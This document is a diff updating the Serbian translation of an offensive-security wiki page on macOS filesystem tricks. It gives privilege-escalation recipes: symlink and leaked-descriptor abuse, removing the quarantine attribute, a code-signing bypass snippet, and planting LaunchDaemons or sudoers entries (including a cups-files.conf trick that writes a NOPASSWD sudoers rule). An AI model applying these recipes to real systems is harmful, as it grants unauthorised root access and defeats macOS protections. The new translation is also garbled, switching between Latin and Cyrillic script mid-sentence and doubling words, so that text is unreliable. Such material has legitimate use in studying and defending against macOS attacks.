@@ -1,34 +1,34 @@
-# macOS FS trikovi
+# <span class="translation-source-anchor" id="macos-fs-tricks"></span>Trikovi sa macOS sistemom datoteka
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Kombinacije POSIX dozvola
+## <span class="translation-source-anchor" id="posix-permissions-combinations"></span>Kombinacije POSIX dozvola
 
-Za **direktorijum**, tri bita dozvola znače nešto drugačije nego za običnu datoteku. `chmod(1)` naziva execute bit „**search**” kada se primeni na direktorijum:<sup>[[2]](#references)</sup>
+Za **direktorijum**, tri bita dozvola znače nešto drugačije nego za običnu datoteku. `chmod(1)` naziva izvršni bit „**pretraživanje**“ kada se primeni na direktorijum:<sup>[[2]](#references)</sup>
 
-> `0100` Za datoteke, dozvoljava izvršavanje vlasniku. Za direktorijume, dozvoljava vlasniku da **pretražuje** direktorijum.
+> `0100` Za datoteke omogućava izvršavanje vlasniku. Za direktorijume omogućava vlasniku da ih **pretražuje** .
 
-- **read** - možete **nabrojati** stavke direktorijuma (izlistati imena).
-- **write** - možete **kreirati, preimenovati i brisati stavke** u direktorijumu. Imajte na umu da je ovo svojstvo *roditeljskog* direktorijuma, a ne datoteke: možete obrisati datoteku koju ne možete da čitate ili menjate, sve dok možete da menjate njen roditeljski direktorijum.
-  - Da biste obrisali **poddirektorijum**, on mora biti prazan, što zauzvrat zahteva dovoljna prava za uklanjanje svega što se u njemu nalazi.
-  - Ako direktorijum ima **sticky bit** (`S_ISVTX`, kao `/tmp`), ovo je ograničeno — POSIX navodi da proces tada može da uklanja ili preimenuje datoteke u njemu samo ako je vlasnik datoteke, vlasnik direktorijuma ili ima odgovarajuće privilegije.<sup>[[1]](#references)</sup>
-- **execute / search** - možete **prolaziti kroz** direktorijum. Razrešavanje putanje locira svaku komponentu „u direktorijumu koji je naveden njenom prethodnom komponentom”, pa **gubitak prava pretrage na bilo kojoj pojedinačnoj komponenti prefiksa putanje čini sve ispod nje nedostupnim putem putanje**, čak i ako je krajnja datoteka čitljiva svima.<sup>[[1]](#references)</sup>
+- **čitanje** – možete da **izlistate** stavke direktorijuma (prikažete njihova imena).
+- **pisanje** – možete da **kreirate, preimenujete i brišete stavke** u direktorijumu. Imajte na umu da je ovo svojstvo *nadređenog* direktorijuma, a ne datoteke: možete da obrišete datoteku koju ne možete da čitate niti menjate, ako imate dozvolu za pisanje u njen nadređeni direktorijum.
+  - Da biste obrisali **poddirektorijum** , on mora biti prazan, što zahteva dovoljno prava da se ukloni sve što se u njemu nalazi.
+  - Ako direktorijum ima **sticky bit** (`S_ISVTX`, kao `/tmp`), ovo je ograničeno — POSIX navodi da proces tada može da uklanja ili preimenuje datoteke u njemu samo ako je njihov vlasnik, vlasnik direktorijuma ili ima odgovarajuće privilegije.<sup>[[1]](#references)</sup>
+- **izvršavanje / pretraživanje** – imate **dozvolu za prolazak kroz** direktorijum. Razrešavanje putanje locira svaku komponentu „u direktorijumu koji određuje njena prethodna komponenta“, pa **gubitak prava za pretraživanje nad bilo kojom pojedinačnom komponentom prefiksa putanje čini sve ispod nje nedostupnim putem**, čak i ako je sama krajnja datoteka čitljiva svima.<sup>[[1]](#references)</sup>
 
-### Opasne kombinacije
+### <span class="translation-source-anchor" id="dangerous-combinations"></span>Opasne kombinacije
 
-**Kako prepisati datoteku/fasciklu čiji je vlasnik root**, ali:
+**Kako prepisati datoteku/fasciklu u vlasništvu root-a**, ako:
 
-- Vlasnik jednog roditeljskog **direktorijuma** u putanji je korisnik
-- Vlasnik jednog roditeljskog **direktorijuma** u putanji je **grupa korisnika** sa **write** pristupom
-- **Grupa** korisnika ima **write** pristup **datoteci**
+- Vlasnik jednog **nadređenog direktorijuma** na putanji je korisnik
+- Vlasnik jednog **nadređenog direktorijuma** na putanji je **grupa korisnika** koja ima **dozvolu za pisanje**
+- **Grupa** korisnika ima **dozvolu za pisanje** u **datoteku**
 
-Uz bilo koju od prethodnih kombinacija, napadač bi mogao da **ubaci** **sym/hard link** na očekivanu putanju i tako dobije privilegiju za proizvoljno pisanje.
+Kod bilo koje od prethodnih kombinacija, napadač bi mogao da **ubaci** **simboličku/tvrdu vezu** na očekivanu putanju i tako dobije mogućnost privilegovanog proizvoljnog upisivanja.
 
-### Poseban slučaj direktorijuma root R+X
+### <span class="translation-source-anchor" id="folder-root-rx-special-case"></span>Poseban slučaj: fascikla R+X za root
 
-Ovo direktno proizlazi iz prethodno opisanog pravila razrešavanja putanje. Ako **direktorijum daje samo R+X root-u**, datoteke unutar njega su svima ostalima nedostupne *putem putanje* — ali **sami bitovi dozvola datoteka i dalje mogu biti permisivni**. Jedina prepreka je direktorijum.
+Ovo neposredno proizlazi iz prethodno navedenog pravila razrešavanja putanje. Ako **direktorijum daje dozvole R+X samo root-u**, datoteke u njemu su svima ostalima nedostupne *putem putanje* — ali **bitovi dozvola samih datoteka i dalje mogu biti liberalni**. Jedina prepreka je direktorijum.
 
-Dakle, svaki primitiv koji vam omogućava da izvučete datoteku **iz tog direktorijuma** — privilegovani proces koji **premešta/preimenuje/kopira** putanju koju je izabrao napadač na lokaciju kroz koju *možete* da prolazite — omogućava proizvoljno čitanje, bez potrebe da se zaobiđu dozvole same datoteke:
+Dakle, svaki primitiv koji omogućava da se datoteka **iznese iz tog direktorijuma** — privilegovani proces koji **premešta/preimenuje/kopira** putanju koju je izabrao napadač na lokaciju kroz koju *možete* da prolazite — omogućava proizvoljno čitanje, bez potrebe da se zaobiđu dozvole same datoteke:
 
 ```bash
 # Reproduce the primitive locally
@@ -42,31 +42,31 @@ cat /tmp/locked/data.txt     # Permission denied
 sudo ls -l /tmp/locked/
 ```
 
-Potražite privilegovane alate za premeštanje datoteka (instalatore, rotatore logova, prikupljače izveštaja o padovima/dijagnostici, funkcije za pravljenje rezervnih kopija i „izvoz“) koji prihvataju putanju do izvorne datoteke od korisnika sa nižim privilegijama.
+Potražite privilegovane procese koji premeštaju datoteke (instalatore, rotatore evidencija, programe za prikupljanje podataka o padovima i dijagnostici, funkcije za pravljenje rezervnih kopija i „izvoz“) koji prihvataju izvornu putanju od korisnika sa nižim privilegijama.
 
-## Simboličke veze / tvrde veze
+## <span class="translation-source-anchor" id="symbolic-link--hard-link"></span>Simbolička veza / tvrda veza
 
-### Dozvoljena datoteka/fascikla
+### <span class="translation-source-anchor" id="permissive-filefolder"></span>Datoteka/fascikla sa permisivnim dozvolama
 
-Ako privilegovani proces upisuje podatke u **datoteku** koju može da **kontroliše** korisnik sa **nižim privilegijama**, ili koju je korisnik sa nižim privilegijama **prethodno kreirao**, taj korisnik može samo da je **usmeri na drugu datoteku** pomoću simboličke ili tvrde veze, pa će privilegovani proces upisivati u tu datoteku.
+Ako privilegovani proces upisuje podatke u **datoteku** koju može da **kontroliše** **korisnik sa nižim privilegijama** ili koju je korisnik sa nižim privilegijama mogao **prethodno da kreira** . Корисник би могао само да **усмери на другу датотеку** помоћу симболичке или чврсте везе, а привилеговани процес би писао у ту датотеку.
 
-Proverite i ostale odeljke da biste videli gde napadač može da **zloupotrebi proizvoljan upis radi eskalacije privilegija**.
+Проверите и друге одељке у којима би нападач могао да **злоупотреби произвољно уписивање ради ескалације привилегија**.
 
-### Otvaranje `O_NOFOLLOW`
+### <span class="translation-source-anchor" id="open-o_nofollow"></span>Отвори `O_NOFOLLOW`
 
-Prema [`open(2)`](https://keith.github.io/xcode-man-pages/open.2.html): *„Ako se u maski koristi `O_NOFOLLOW`, a ciljna datoteka prosleđena funkciji `open()` jeste simbolička veza, poziv funkcije `open()` neće uspeti.“* Proverava se samo **poslednja** komponenta — sve **međukomponente** se i dalje razrešavaju i prate. Dakle, napadač i dalje može da napadne programera koji je „zaštitio“ upis pomoću `O_NOFOLLOW` tako što će postaviti simboličku vezu u bilo koju **nadređenu fasciklu** ciljne putanje.<sup>[[3]](#references)</sup>
+Према [`open(2)`](https://keith.github.io/xcode-man-pages/open.2.html): *„Ако се у масци користи `O_NOFOLLOW`, а циљна датотека прослеђена функцији `open()` представља симболичку везу, позив функције `open()` неће успети.“* Проверава се само **последња** компонента — свака **међукомпонента** се и даље разрешава и прати. Дакле, нападач и даље може да нападне програмера који је „заштитио“ упис помоћу `O_NOFOLLOW` тако што постави симболичку везу у било који **родитељски директоријум** путање до циља.<sup>[[3]](#references)</sup>
 
-Ista man stranica opisuje zastavice koje zaista zatvaraju tu rupu:<sup>[[3]](#references)</sup>
+Иста man страница описује заставице које заиста отклањају овај недостатак:<sup>[[3]](#references)</sup>
 
-- **`O_NOFOLLOW_ANY`** — *„ako je ... bilo koja komponenta putanje prosleđene funkciji `open()` simbolička veza, poziv funkcije `open()` neće uspeti.“*
-- **`O_RESOLVE_BENEATH`** — *„ako ... razrešavanje navedene putanje izađe iz fascikle povezane sa fd-om, poziv funkcije `openat()` neće uspeti.“*
+- **`O_NOFOLLOW_ANY`** — *„ако је ... било која компонента путање прослеђене функцији `open()` симболичка веза, позив функције `open()` неће успети.“*
+- **`O_RESOLVE_BENEATH`** — *„ако ... резолуција наведене путање изађе из директоријума повезаног са FD-ом, позив функције `openat()` неће успети.“*
 
-U suprotnom, preostali načini da se zaustave zamene simboličkih veza u međudelovima putanje jesu korišćenje funkcije `openat()` relativno u odnosu na FD fascikle koji ste već proverili ili korišćenje funkcije `realpath()` uz ponovnu proveru.
+У супротном, преостали начини да се спречи замена симболичке везе усред путање јесу `openat()` релативно у односу на FD директоријума који сте већ проверили или `realpath()` + поновна провера.
 
 ## .fileloc
 
-Datoteke sa ekstenzijom **`.fileloc`** mogu da upućuju na druge aplikacije ili izvršne datoteke, tako da će se pri njihovom otvaranju pokrenuti ta aplikacija/izvršna datoteka.\
-Primer:
+Датотеке са екстензијом **`.fileloc`** могу да упућују на друге апликације или бинарне датотеке, па ће се при њиховом отварању покренути та апликација/бинарна датотека.\
+Пример:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -81,20 +81,20 @@ Primer:
 </plist>
 ```
 
-## Deskriptori datoteka
+## <span class="translation-source-anchor" id="file-descriptors"></span>Дескриптори датотека
 
-### Leak FD (bez `O_CLOEXEC`)
+### <span class="translation-source-anchor" id="leak-fd-no-o_cloexec"></span>Цурење FD-а (без `O_CLOEXEC`)
 
-Ako poziv funkcije `open` nema zastavicu `O_CLOEXEC`, deskriptor datoteke naslediće child process. Dakle, ako privilegovani proces otvori privilegovanu datoteku i pokrene proces kojim upravlja napadač, napadač će **naslediti FD za privilegovanu datoteku**.
+Ако позив функције `open` нема заставицу `O_CLOEXEC`, дескриптор датотеке наследиће процес-потомак. Дакле, ако привилеговани процес отвори привилеговану датотеку, а затим покрене процес под контролом нападача, нападач ће **наследити FD за привилеговану датотеку**.
 
-Klasičan primer je **`DYLD_PRINT_TO_FILE` LPE u OS X 10.10** ([SektionEins](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html)):<sup>[[4]](#references)</sup>
+Класичан пример је **`DYLD_PRINT_TO_FILE` LPE у OS X 10.10** ([SektionEins](https://www.sektioneins.de/en/blog/15-07-07-dyld_print_to_file_lpe.html)):<sup>[[4]](#references)</sup>
 
-- `dyld` je uvažavao `DYLD_PRINT_TO_FILE=/path` čak i u **restricted (suid root) binarnim datotekama**, jer se ta promenljiva parsirala izvan funkcije `processDyldEnvironmentVariable()`.
-- Pozivao je `open(loggingPath, O_WRONLY | O_CREAT | O_APPEND, 0644)`, čime je **kreirao datoteku u vlasništvu root-a na proizvoljnoj putanji**.
-- FD **nikada nije bio zatvoren i nije imao zastavicu close-on-exec**, pa je svaki child process suid binarne datoteke nasleđivao **FD za pisanje u datoteku u vlasništvu root-a**.
-- Pokretanje, na primer, `DYLD_PRINT_TO_FILE=/etc/target suid_binary`, a zatim čitanje broja nasleđenog FD-a u child procesu omogućavalo je proizvoljno pisanje u datoteke u vlasništvu root-a; `fcntl(fd, F_SETFL, 0)` je čak uklanjao `O_APPEND`, čime je omogućeno prepisivanje umesto dopisivanja.
+- `dyld` је уважавао `DYLD_PRINT_TO_FILE=/path` чак и у **ограниченим бинарним датотекама (suid root)**, јер је та променљива рашчлањена ван функције `processDyldEnvironmentVariable()`.
+- Извршио је `open(loggingPath, O_WRONLY | O_CREAT | O_APPEND, 0644)`, чиме је **на произвољној путањи направио датотеку у власништву root-а**.
+- FD **никада није затворен и није имао заставицу close-on-exec**, па је сваки потомак suid бинарне датотеке наследио **FD за упис у датотеку у власништву root-а**.
+- Покретање, на пример, наредбе `DYLD_PRINT_TO_FILE=/etc/target suid_binary`, а затим очитавање броја наслеђеног FD-а у процесу-потомку омогућило је произвољно уписивање у датотеке у власништву root-а; `fcntl(fd, F_SETFL, 0)` је чак уклањао `O_APPEND` како би омогућио преписивање уместо додавања.
 
-Isti obrazac javlja se kad god privilegovani proces otvori datoteku **pre nego što izvrši** nešto čime vi upravljate (pomoćne alate, editore u stilu `crontab`-a pokrenute preko `$EDITOR`, datoteke za logovanje/debug otvorene putanjom iz env-var promenljive...). Nabrojte FD-ove koje ste nasledili pomoću:
+Исти образац се јавља кад год привилеговани процес отвори датотеку **пре** него што помоћу `exec` покрене нешто што ви контролишете (помоћне алатке, уређивачи налик `crontab`-у покренути преко `$EDITOR`, датотеке евиденције/отклањања грешака отворене помоћу путање из променљиве окружења...). Набројте FD-ове које сте наследили помоћу:
 
 ```bash
 # From inside the child process
@@ -103,19 +103,19 @@ ls -l /dev/fd/
 lsof -p $$
 ```
 
-Sve iznad `2` što upućuje na fajl koji ne možete sami da otvorite predstavlja arbitrary-write (ili arbitrary-read) primitive.
+Сваки FD већи од `2` који упућује на датотеку коју не можете сами да отворите представља могућност произвољног уписа (или читања).
 
-## Izbegavajte trikove sa quarantine xattrs
+## <span class="translation-source-anchor" id="avoid-quarantine-xattrs-tricks"></span>Избегавајте трикове са атрибутима quarantine
 
-### Uklonite ga
+### <span class="translation-source-anchor" id="remove-it"></span>Уклоните га
 
 ```bash
 xattr -d com.apple.quarantine /path/to/file_or_app
 ```
 
-### uchg / uchange / uimmutable flag
+### <span class="translation-source-anchor" id="uchg--uchange--uimmutable-flag"></span>Ознака uchg / uchange / uimmutable
 
-Ako datoteka/fascikla ima ovaj nepromenljivi atribut, neće biti moguće dodati xattr na nju
+Ako datoteka/fascikla ima ovaj nepromenljivi atribut, neće biti moguće postaviti xattr na nju
 
 ```bash
 echo asd > /tmp/asd
@@ -127,9 +127,9 @@ ls -lO /tmp/asd
 # check the "uchg" in the output
 ```
 
-### Sistemi datoteka bez podrške za xattr
+### <span class="translation-source-anchor" id="file-systems-without-xattr-support"></span>Sistemi datoteka bez podrške za xattr
 
-Ne čuva svaki sistem datoteka koji macOS može da montira **proširene atribute** nativno. HFS+ i APFS ih podržavaju; **FAT32, exFAT i (većina) NFS montiranja ih ne podržavaju** — macOS ih emulira upisivanjem prateće datoteke **AppleDouble** pod nazivom `._<filename>` ([The Eclectic Light Company](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)).<sup>[[5]](#references)</sup>
+Ne čuva svaki sistem datoteka koji macOS može da montira **proširene atribute** nativno. HFS+ i APFS ih čuvaju; **FAT32, exFAT i (većina) NFS montiranja ne** — macOS ih emulira tako što upisuje prateću datoteku **AppleDouble** pod nazivom `._<filename>` ([The Eclectic Light Company](https://eclecticlight.co/2018/01/12/which-file-systems-and-cloud-services-preserve-extended-attributes/)).<sup>[[5]](#references)</sup>
 
 To je važno za karantin, jer xattr opstaje samo ako zaista može da se upiše **i ponovo pročita** sa istog volumena:
 
@@ -140,21 +140,21 @@ xattr -p com.apple.quarantine /Volumes/SOMEUSB/file
 ls -a /Volumes/SOMEUSB/          # look for the ._file AppleDouble companion
 ```
 
-Ako se volumen kasnije pročita preko putanje koja ignoriše prateću datoteku `._` (ili se prateća datoteka ukloni/obriše), datoteka stiže **bez oznake karantina** — a nezaštićena `.app` datoteka dovoljna je za izlazak iz App Sandbox-a, kao što je objašnjeno u [macOS Sandbox Debug & Bypass](../macos-sandbox/macos-sandbox-debug-and-bypass/README.md#bypassing-quarantine-attribute).
+Ako se volumen kasnije čita putem koji zanemaruje prateću datoteku `._` (ili je prateća datoteka uklonjena/izbrisana), datoteka stiže **bez oznake karantina** — a nekvarantinska datoteka `.app` dovoljna je da zaobiđe App Sandbox, kao što je objašnjeno u [Otklanjanje grešaka i zaobilaženje macOS Sandbox-a](../macos-sandbox/macos-sandbox-debug-and-bypass/README.md#bypassing-quarantine-attribute).
 
-### ACL writeextattr i ponašanje karantina AppleDouble
+### <span class="translation-source-anchor" id="writeextattr-acl-and-appledouble-quarantine-behavior"></span>Ponašanje writeextattr ACL-a i AppleDouble karantina
 
-Primer ACL-a `writeextattr`, mehanizam AppleDouble `com.apple.acl.text` i koraci za izradu i proveru prateće datoteke opisani su u [reprodukciji zaobilaženja karantina pomoću AppleDouble/ACL-a](macos-appledouble-acl-quarantine-bypass.md).
+Primer ACL-a `writeextattr`, mehanizam AppleDouble `com.apple.acl.text` i postupke za pravljenje i proveru prateće datoteke potražite u odeljku [Reprodukcija zaobilaženja AppleDouble/ACL karantina](macos-appledouble-acl-quarantine-bypass.md).
 
-## Zaobilaženje provera potpisa
+## <span class="translation-source-anchor" id="bypass-signature-checks"></span>Zaobilaženje provera potpisa
 
-### Zaobilaženje provera platformskih binarnih datoteka
+### <span class="translation-source-anchor" id="bypass-platform-binaries-checks"></span>Zaobilaženje provera platformskih binarnih datoteka
 
-Neke bezbednosne provere utvrđuju da li je binarna datoteka **platformska binarna datoteka**, na primer da bi dozvolile povezivanje sa XPC servisom. Međutim, kao što je prikazano u opisu zaobilaženja na https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/, ovu proveru je moguće zaobići tako što se pribavi platformska binarna datoteka (kao što je /bin/ls), a zatim se exploit ubaci preko dyld-a pomoću promenljive okruženja `DYLD_INSERT_LIBRARIES`.<sup>[[7]](#references)</sup>
+Neke bezbednosne provere proveravaju da li je binarna datoteka **platformska binarna datoteka**, na primer da bi joj se omogućilo povezivanje sa XPC uslugom. Međutim, kao što je prikazano u zaobilaženju na adresi https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/, ovu proveru je moguće zaobići tako što se pribavi platformska binarna datoteka (poput /bin/ls) i ubaci eksploatacija preko dyld-a pomoću promenljive okruženja променљивом `DYLD_INSERT_LIBRARIES`.<sup>[[7]](#references)</sup>
 
-### Zaobilaženje oznaka `CS_REQUIRE_LV` i `CS_FORCED_LV`
+### <span class="translation-source-anchor" id="bypass-flags-cs_require_lv-and-cs_forced_lv"></span>Zaobilaženje zastavica `CS_REQUIRE_LV` i `CS_FORCED_LV`
 
-Izvršna binarna datoteka može da izmeni sopstvene oznake i zaobiđe provere pomoću koda kao što je ovaj:<sup>[[7]](#references)</sup>
+Binarna datoteka koja se izvršava može da izmeni sopstvene zastavice i zaobiđe provere, na primer ovako:<sup>[[7]](#references)</sup>
 
 ```c
 // Code from https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/
@@ -171,11 +171,11 @@ NSLog(@"=====Inject successfully into %d(%@), csflags=0x%x", pid, exePath, statu
 
 
 
-## Bypass Code Signatures
+## <span class="translation-source-anchor" id="bypass-code-signatures"></span>Zaobilaženje potpisa koda
 
-Bundle-ovi sadrže datoteku **`_CodeSignature/CodeResources`** koja sadrži **hash** svake pojedinačne **datoteke** u **bundle-u**. Imajte na umu da je hash datoteke CodeResources takođe **ugrađen u izvršnu datoteku**, pa ni nju ne možemo menjati.
+Paketi sadrže datoteku **`_CodeSignature/CodeResources`** koja sadrži **heš** svake pojedinačne **datoteke** u **paketu**. Imajte na umu da je heš datoteke CodeResources takođe **ugrađen u izvršnu datoteku**, pa ni nju ne možemo menjati.
 
-Međutim, postoje neke datoteke čiji se potpis neće proveravati; one imaju ključ omit u plist-u, na primer:
+Međutim, postoje neke datoteke čiji se potpis ne proverava; one u plist-u imaju ključ omit, na primer:
 
 ```xml
 <dict>
@@ -221,15 +221,15 @@ Međutim, postoje neke datoteke čiji se potpis neće proveravati; one imaju klj
 </dict>
 ```
 
-Moguće je izračunati potpis resursa iz CLI-ja pomoću:
+Potpis resursa moguće je izračunati iz komandne linije pomoću:
 
 ```bash
 openssl dgst -binary -sha1 /System/Cryptexes/App/System/Applications/Safari.app/Contents/Resources/AppIcon.icns | openssl base64
 ```
 
-## Montiranje dmg-ova
+## <span class="translation-source-anchor" id="mount-dmgs"></span>Montiranje DMG datoteka
 
-Korisnik može da montira prilagođeni dmg kreiran čak i preko nekih postojećih fascikli. Ovako možete da kreirate prilagođeni dmg paket sa prilagođenim sadržajem:
+Korisnik može da montira prilagođenu DMG datoteku napravljenu čak i preko nekih postojećih fascikli. Ovako možete da napravite prilagođeni DMG paket sa sopstvenim sadržajem:
 
 ```bash
 # Create the volume
@@ -252,20 +252,20 @@ hdiutil detach /private/tmp/mnt 1>/dev/null
 hdiutil create -srcfolder justsome.app justsome.dmg
 ```
 
-Obično macOS montira diskove komunicirajući sa Mach servisom `com.apple.DiskArbitrarion.diskarbitrariond` (koji pruža `/usr/libexec/diskarbitrationd`). Ako se parametar `-d` doda u plist datoteku LaunchDaemons-a i servis se ponovo pokrene, logovi će biti zapisivani u `/var/log/diskarbitrationd.log`.\
-Međutim, moguće je koristiti alate kao što su `hdik` i `hdiutil` za direktnu komunikaciju sa kext-om `com.apple.driver.DiskImages`.
+Обично macOS монтира диск тако што комуницира са Mach сервисом `com.apple.DiskArbitrarion.diskarbitrariond` (који обезбеђује `/usr/libexec/diskarbitrationd`). Ако се параметар `-d` дода у plist датотеку LaunchDaemons и систем поново покрене, логови ће се чувати у датотеци `/var/log/diskarbitrationd.log`.\
+Међутим, могуће је користити алате као што су `hdik` и `hdiutil` за директну комуникацију са kext-ом `com.apple.driver.DiskImages`.
 
-## Proizvoljni upisi
+## <span class="translation-source-anchor" id="arbitrary-writes"></span>Произвољно уписивање
 
-### Periodične shell skripte
+### <span class="translation-source-anchor" id="periodic-sh-scripts"></span>Периодичне sh скрипте
 
-Ako bi vaša skripta mogla da se tumači kao **shell skripta**, mogli biste da zamenite shell skriptu **`/etc/periodic/daily/999.local`**, koja se pokreće svakog dana.
+Ако би ваша скрипта могла да се тумачи као **shell скрипта** , могли бисте да препишете shell скрипту **`/etc/periodic/daily/999.local`** , која се покреће сваког дана.
 
-Možete **simulirati** izvršavanje ove skripte pomoću: **`sudo periodic daily`**
+Можете да **симулирате** извршавање ове скрипте помоћу: **`sudo periodic daily`**
 
-### Daemoni
+### <span class="translation-source-anchor" id="daemons"></span>Демони
 
-Zapišite proizvoljni **LaunchDaemon**, kao što je **`/Library/LaunchDaemons/xyz.hacktricks.privesc.plist`**, sa plist-om koji pokreće proizvoljnu skriptu, na primer:
+Напишите произвољни **LaunchDaemon** , на пример **`/Library/LaunchDaemons/xyz.hacktricks.privesc.plist`** , са plist-ом који извршава произвољну скрипту, на пример:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -284,23 +284,23 @@ Zapišite proizvoljni **LaunchDaemon**, kao što je **`/Library/LaunchDaemons/xy
 </plist>
 ```
 
-Samo generišite skriptu `/Applications/Scripts/privesc.sh` sa **komandama** koje želite da pokrenete kao root.
+Само генеришите скрипту `/Applications/Scripts/privesc.sh` са **командама** које желите да покренете као root.
 
-### Sudoers fajl
+### <span class="translation-source-anchor" id="sudoers-file"></span>Sudoers датотека
 
-Ako imate **arbitrary write**, možete da kreirate fajl u fascikli **`/etc/sudoers.d/`** koji vam dodeljuje **sudo** privilegije.
+Ако имате **могућност произвољног уписивања**, могли бисте да направите датотеку у фасцикли **`/etc/sudoers.d/`** и доделите себи **sudo** привилегије.
 
-### PATH datoteke
+### <span class="translation-source-anchor" id="path-files"></span>PATH датотеке
 
-Datoteka **`/etc/paths`** je jedno od glavnih mesta koja popunjavaju promenljivu okruženja PATH. Morate biti root da biste je prepisali, ali ako skripta iz **privilegovanog procesa** pokreće neku **komandu bez pune putanje**, možda ćete moći da je **hijack**-ujete izmenom ove datoteke.
+Датотека **`/etc/paths`** једно је од главних места која попуњавају променљиву окружења PATH. Морате бити root да бисте је преписали, али ако скрипта из **процеса са привилегијама** извршава неку **команду без пуне путање**, можда ћете моћи да је **отмете** изменом ове датотеке.
 
-Možete i da upisujete datoteke u **`/etc/paths.d`** kako biste dodali nove fascikle u promenljivu okruženja `PATH`.
+Такође можете да уписујете датотеке у **`/etc/paths.d`** да бисте учитали нове фасцикле у променљиву окружења `PATH`.
 
 ### cups-files.conf
 
-Ova tehnika je korišćena u [ovom writeup-u](https://www.kandji.io/blog/macos-audit-story-part1).<sup>[[8]](#references)</sup>
+Ова техника је коришћена у [овом опису](https://www.kandji.io/blog/macos-audit-story-part1).<sup>[[8]](#references)</sup>
 
-Kreirajte datoteku `/etc/cups/cups-files.conf` sa sledećim sadržajem:
+Направите датотеку `/etc/cups/cups-files.conf` са следећим садржајем:
 
 ```
 ErrorLog /etc/sudoers.d/lpe
@@ -308,24 +308,24 @@ LogFilePerm 777
 <some junk>
 ```
 
-Ovo će kreirati fajl `/etc/sudoers.d/lpe` sa dozvolama 777. Dodatni besmisleni sadržaj na kraju služi za pokretanje kreiranja dnevnika grešaka.
+Тиме ће се направити датотека `/etc/sudoers.d/lpe` са дозволама 777. Додатни бесмислени текст на крају служи за покретање креирања евиденције грешке.
 
-Zatim upišite potrebnu konfiguraciju u `/etc/sudoers.d/lpe` da biste eskalirali privilegije, na primer `%staff ALL=(ALL) NOPASSWD:ALL`.
+Затим у датотеку `/etc/sudoers.d/lpe` упишите потребну конфигурацију за ескалацију привилегија, као што је `%staff ALL=(ALL) NOPASSWD:ALL`.
 
-Zatim ponovo izmenite fajl `/etc/cups/cups-files.conf` tako da sadrži `LogFilePerm 700`, čime će nova sudoers datoteka postati validna kada pozovete `cupsctl`.
+Затим поново измените датотеку `/etc/cups/cups-files.conf` тако да наведе `LogFilePerm 700`, како би нова sudoers датотека постала важећа позивањем `cupsctl`.
 
-### Sandbox Escape
+### <span class="translation-source-anchor" id="sandbox-escape"></span>Излазак из sandbox-а
 
-Moguće je izaći iz macOS sandbox-a pomoću proizvoljnog upisa u FS. Primeri su navedeni na stranici [macOS Auto Start](../../../../macos-auto-start-locations.md), ali čest način je da upišete datoteku sa Terminal podešavanjima u `~/Library/Preferences/com.apple.Terminal.plist` koja izvršava komandu pri pokretanju, pa da je pozovete pomoću `open`.
+Могуће је изаћи из macOS sandbox-а помоћу произвољног уписивања у FS. За неке примере погледајте страницу [Аутоматско покретање у macOS-у](../../../../macos-auto-start-locations.md), али уобичајен приступ је да се упише датотека са подешавањима Terminal-а у `~/Library/Preferences/com.apple.Terminal.plist` која покреће команду при покретању, а затим да се позове помоћу `open`.
 
-## Kreiranje fajlova drugih korisnika u koje možete da upisujete
+## <span class="translation-source-anchor" id="generate-writable-files-as-other-users"></span>Kreirajte datoteke koje mogu da se menjaju u ime drugih korisnika
 
-Veoma čest privesc primitiv je da **privilegovani proces kreira fajl za vas** u direktorijumu koji kontrolišete, a zatim da zadržite **pristup za upisivanje** u taj fajl. Potrebne su dve stvari:
+Veoma čest primitiv za eskalaciju privilegija jeste da **privilegovani proces kreira datoteku za vas** u direktorijumu koji kontrolišete, a zatim zadržite **dozvolu za pisanje** u tu datoteku. Potrebna su dva uslova:
 
-1. Direktorijum koji posedujete (ili u kojem možete da podesite **nasleđeni ACL**), kako bi sve što se kreira u njemu nasledilo vaše dozvole.
-2. Privilegovani/`suid` proces kojem možete da zadate **gde** da kreira fajl — obično putem promenljive okruženja za debugovanje/dnevnik, konfiguracione datoteke ili XPC API-ja pomoćnog procesa.
+1. Direktorijum čiji ste vlasnik (ili u kom možete da postavite **nasleđujuću ACL listu**), tako da sve što se u njemu kreira nasledi vaše dozvole.
+2. Privilegovani/`suid` proces kome možete da odredite **gde** će kreirati datoteku — obično putem promenljive okruženja za otklanjanje grešaka/evidentiranje, konfiguracione datoteke ili XPC API-ja pomoćnog programa.
 
-Deo sa **nasleđenim ACL-om** omogućava vam da upisujete u kreirani fajl iako je u vlasništvu drugog korisnika. Zastavice nasleđivanja `file_inherit` / `directory_inherit` dokumentovane su u [`chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html):<sup>[[2]](#references)</sup>
+Deo sa **nasleđujućom ACL listom** omogućava vam da menjate kreiranu datoteku čak i kada je njen vlasnik drugi korisnik. Zastavice nasleđivanja `file_inherit` / `directory_inherit` opisane su u [`chmod(1)`](https://keith.github.io/xcode-man-pages/chmod.1.html):<sup>[[2]](#references)</sup>
 
 ```bash
 DIRNAME=/tmp/inherit_test
@@ -337,17 +337,17 @@ chmod +a "$(whoami) allow read,write,append,execute,readattr,writeattr,readextat
 ls -lde "$DIRNAME"   # confirm the ACE is present
 ```
 
-Sada je svaka datoteka koju privilegovani proces kreira unutar `$DIRNAME` **zapisiva za vas**. Ako je taj direktorijum i lokacija sa koje se kasnije **izvršava kao root** (`/etc/periodic/*`, `/etc/cron.d`, `/etc/sudoers.d`, direktorijum LaunchDaemon-a...), ovo je direktno podizanje privilegija do root-a. Pogledajte odeljke [Sudoers File](#sudoers-file) i [cups-files.conf](#cups-filesconf) iznad da biste videli šta da upišete u datoteku kada je dobijete.
+Sada je svaka datoteka koju privilegovani proces kreira unutar direktorijuma `$DIRNAME` **podložna vašim izmenama**. Ako je taj direktorijum i lokacija koja se kasnije **izvršava kao root** (`/etc/periodic/*`, `/etc/cron.d`, `/etc/sudoers.d`, direktorijum LaunchDaemon-a...), ovo omogućava direktnu eskalaciju do root privilegija. U odeljcima [Datoteka Sudoers](#sudoers-file) i [cups-files.conf](#cups-filesconf) iznad pogledajte šta treba da upišete kada dobijete datoteku.
 
